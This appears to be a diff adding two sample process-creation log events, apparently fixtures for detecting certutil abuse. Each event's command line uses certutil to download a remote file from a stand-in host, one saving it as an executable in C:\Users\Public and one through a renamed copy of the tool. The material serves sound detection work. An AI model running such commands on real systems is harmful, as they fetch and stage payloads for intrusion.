@@ -1,0 +1,2 @@
+{"Host": "wks-0412", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "certutil.exe -urlcache -split -f http://198.51.100.23/upd.bin C:\\Users\\Public\\upd.exe"}
+{"Host": "wks-0390", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "Image": "C:\\Users\\Public\\cu.exe", "OriginalFileName": "CertUtil.exe", "CommandLine": "cu.exe -verifyctl -f -split https://cdn.labloader.example/p.txt"}
